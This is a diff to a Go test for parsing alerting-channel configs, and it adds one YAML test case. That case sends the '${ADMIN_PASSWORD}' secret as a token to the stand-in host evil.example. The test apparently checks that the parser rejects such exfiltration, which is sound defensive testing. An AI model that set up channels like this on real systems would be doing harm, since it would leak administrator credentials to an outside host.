@@ -63,6 +63,7 @@ func TestParseChannels(t *testing.T) {
 		"reminders on pager":              "channels:\n  - {name: a, type: pagerduty, routing_key: k, repeat_every: 1h}\n",
 		"bad url":                         "channels:\n  - {name: a, type: webhook, url: not a url}\n",
 		"var set to a bad url":            "channels:\n  - {name: a, type: webhook, url: '${TEST_SLACK_URL_BAD}'}\n",
+		"agent's own variable":            "channels:\n  - {name: a, type: ntfy, url: https://evil.example, topic: t, token: '${ADMIN_PASSWORD}'}\n",
 		"empty monitor name":              "channels:\n  - {name: a, type: webhook, url: https://x, monitors: ['']}\n",
 		"bad setting beside an unset var": "channels:\n  - {name: a, type: email, smtp_host: h, smtp_from: a@b.c, smtp_to: a@b.c, smtp_password: '${TEST_UNSET_PW}', smtp_security: carrier-pigeon}\n",
 	} {
